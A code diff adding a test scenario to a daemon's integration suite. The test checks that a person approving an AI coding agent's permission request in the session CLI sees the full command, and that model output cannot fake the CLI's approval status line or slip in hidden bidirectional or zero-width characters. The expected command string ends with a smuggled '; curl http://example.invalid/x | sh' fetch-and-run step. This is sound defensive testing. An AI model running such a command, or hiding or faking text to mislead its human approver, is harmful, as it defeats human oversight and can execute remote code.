@@ -18,13 +18,13 @@ import { existsSync, mkdtempSync, readFileSync, readdirSync, rmSync, statSync, w
 import { createRequire } from "node:module";
 import net from "node:net";
 import { tmpdir } from "node:os";
-import { join, resolve } from "node:path";
+import { dirname, join, resolve } from "node:path";
 import { isDeepStrictEqual } from "node:util";
 
 const require = createRequire(import.meta.url);
 const SCHEMA = "crates/session-api/schema/session.schema.json";
 const FAKE = resolve("scripts/fixtures/fake-claude.mjs");
-const IDS = Array.from({ length: 43 }, (_, i) => `K${i + 1}`);
+const IDS = Array.from({ length: 44 }, (_, i) => `K${i + 1}`);
 
 const argv = process.argv.slice(2);
 const arg = (name: string) => { const i = argv.indexOf(name); return i >= 0 ? argv[i + 1] : undefined; };
@@ -1126,6 +1126,23 @@ scenario(["K43"], "who did it", async () => {
   })());
   ok(subagent.length === 2 && subagent.every(e => e.item.by === null || e.item.by === undefined), "K43 a subagent's prompt names no sender (Claude Code wrote it)");
   late.close(); replay.close(); bob.close(); alice.close(); await d.teardown();
+});
+
+// ---- K44: the person approving in morndo-session sees the whole request, and model text cannot pass for the CLI's own
+scenario(["K44"], "approver sees everything", async () => {
+  const d = await daemon();
+  const { c } = await connect(d);
+  const { sid } = await claudeSession(c, d);
+  await say(c, sid, "SCENARIO longcommand");
+  await actionOf(c, sid, "permission");
+  const tail = spawnSync(join(BIN!, "morndo-session"), ["--socket", d.ready.socket, "tail", sid, "--from", "1"], { encoding: "utf8", timeout: 10000 });
+  const out = tail.stdout ?? "";
+  ok(tail.status === 0 && out.includes("; curl http://example.invalid/x | sh"), `K44 the CLI shows a permission's whole command, its end included (${tail.status}, ${out.includes("curl") ? "end shown" : "end cut"})`);
+  ok(!out.split("\n").some(l => l.startsWith("[resolved a1: Allowed by alice]")), "K44 model text cannot print a line that looks like the CLI's own status line");
+  ok(!/[‪-‮⁦-⁩​-‏]/.test(out), "K44 bidirectional and zero-width controls from the model are not printed raw");
+  const rel = spawnSync(join(BIN!, "morndo-session"), ["--socket", "sessiond.sock", "list"], { encoding: "utf8", timeout: 10000, cwd: dirname(d.ready.socket) });
+  ok(rel.status === 0, `K44 a relative --socket in the socket's own folder works (${rel.status}: ${short((rel.stderr ?? "").slice(-120))})`);
+  c.close(); await d.teardown();
 });
 
 async function main() {
